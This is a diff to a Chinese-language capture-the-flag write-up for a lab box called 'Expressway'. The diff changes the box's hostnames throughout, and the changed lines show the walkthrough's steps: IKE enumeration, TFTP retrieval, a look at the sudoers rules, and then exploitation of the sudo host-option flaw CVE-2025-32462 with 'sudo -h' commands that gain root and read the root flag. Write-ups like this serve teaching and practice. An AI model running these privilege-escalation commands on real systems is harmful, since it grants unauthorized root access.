@@ -7,7 +7,7 @@ Expressway 是一台以 Linux 网络服务和本地权限边界为核心的靶�
 
 本重建使用 Debian 13 Trixie 容器、真实 strongSwan、tftpd-hpa、OpenSSH，以及从 sudo-project 上游固定提交编译的两份 sudo。原机观察到的是 Debian 14 系列系统和 OpenSSH 10.0p2；容器中的 SSH 包版本略有差异，这一差异不影响本题的凭据复用路径。IKE 守护进程的具体原版实现没有可靠证据，因此靶机使用真实 strongSwan 重建相同的协议行为，而不是伪造 UDP 响应。
 
-目标服务可直接通过靶机 IP 访问 IKE、TFTP 和 SSH，无需攻击机配置 hosts 或 DNS。IKE 身份响应和 sudo 策略中出现的 `expressway.trytopwn.test`、`offramp.expressway.trytopwn.test` 是服务/授权配置中的主机名线索；后者不是第二台主机，也不需要映射到另一个地址。
+目标服务可直接通过靶机 IP 访问 IKE、TFTP 和 SSH，无需攻击机配置 hosts 或 DNS。IKE 身份响应和 sudo 策略中出现的 `expressway.ttp`、`off.expressway.ttp` 是服务/授权配置中的主机名线索；后者不是第二台主机，也不需要映射到另一个地址。
 
 本题有两个独立 Flag 阶段：普通 Linux 用户 `ike` 的 User Flag，以及容器 root 的 Root Flag。TFTP 中的 Cisco 配置和 Squid 历史日志提供额外枚举线索，不额外设置 Flag。容器 root 与宿主机 root 是不同的权限边界；靶机不依赖 Docker Socket、特权容器或宿主机挂载。
 <!-- TTP-WRITEUP:COMMON:END -->
@@ -30,7 +30,7 @@ ike-scan -A <TARGET_IP>
 目标的身份为：
 
 ```text
-ID(Type=ID_USER_FQDN, Value=ike@expressway.trytopwn.test)
+ID(Type=ID_USER_FQDN, Value=ike@expressway.ttp)
 ```
 
 这说明对端使用的 IKE 身份与 Linux 账户名称 `ike` 有关联。它还不是 SSH 登录凭据，但为后续检查提供了明确线索。
@@ -87,7 +87,7 @@ tftp <TARGET_IP> -c get ciscortr.cfg
 grep -r 'expressway' /var/log/squid/ 2>/dev/null
 ```
 
-其中的 `offramp.expressway.trytopwn.test` 会在下一阶段发挥作用。这里应把“日志中出现某个主机名”视为枚举线索，而不是证明该主机当前在线或存在第二个网络节点。
+其中的 `off.expressway.ttp` 会在下一阶段发挥作用。这里应把“日志中出现某个主机名”视为枚举线索，而不是证明该主机当前在线或存在第二个网络节点。
 
 ### 阶段验证与防护
 
@@ -118,14 +118,14 @@ sudo -l
 `ike` 在当前主机上没有常规的免密 sudo 授权。关键配置位于 sudoers 的主机规则：
 
 ```sudoers
-Host_Alias SERVERS = expressway.trytopwn.test, offramp.expressway.trytopwn.test
-Host_Alias PROD = expressway.trytopwn.test
+Host_Alias SERVERS = expressway.ttp, off.expressway.ttp
+Host_Alias PROD = expressway.ttp
 
 ike SERVERS, !PROD = NOPASSWD:ALL
-ike offramp.expressway.trytopwn.test = NOPASSWD:ALL
+ike off.expressway.ttp = NOPASSWD:ALL
 ```
 
-第一条用户规则允许 `ike` 在 `SERVERS` 中的主机执行免密命令，但同时用 `!PROD` 排除生产主机。当前容器名为 `expressway.trytopwn.test`，所以正常策略应拒绝该用户在当前主机上获得免密 root。相反，`offramp.expressway.trytopwn.test` 位于 `SERVERS` 中，却不属于 `PROD`，因此对应规则允许免密执行命令。后面那条显式 `offramp` 规则是源机配置中保留的冗余规则。
+第一条用户规则允许 `ike` 在 `SERVERS` 中的主机执行免密命令，但同时用 `!PROD` 排除生产主机。当前容器名为 `expressway.ttp`，所以正常策略应拒绝该用户在当前主机上获得免密 root。相反，`off.expressway.ttp` 位于 `SERVERS` 中，却不属于 `PROD`，因此对应规则允许免密执行命令。后面那条显式 `offramp` 规则是源机配置中保留的冗余规则。
 
 ### CVE-2025-32462：主机参数与本地策略判断不一致
 
@@ -134,9 +134,9 @@ sudo 的 `-h` / `--host` 参数用于在列出权限时指定要查询的主机�
 因此，Squid 历史日志中的主机名并不是装饰信息。将它与 sudoers 的 `Host_Alias` 规则对应起来，就能解释为什么这个名字能够匹配免密规则：
 
 ```bash
-sudo -h offramp.expressway.trytopwn.test id
-sudo -h offramp.expressway.trytopwn.test -i
-sudo -h offramp.expressway.trytopwn.test -n /bin/sh -c 'id -u; cat /root/root.txt'
+sudo -h off.expressway.ttp id
+sudo -h off.expressway.ttp -i
+sudo -h off.expressway.ttp -n /bin/sh -c 'id -u; cat /root/root.txt'
 ```
 
 实际命令仍在当前容器中执行；被伪造的是 sudo 用于授权判断的主机身份，而不是网络连接目标。若成功，`id` 会显示 UID 0。这个区别很重要：该漏洞不是通过 SSH 到达另一台主机，也不是把 `offramp` 解析成新的 IP，而是本地 sudo 对主机策略作出了错误的授权决定。
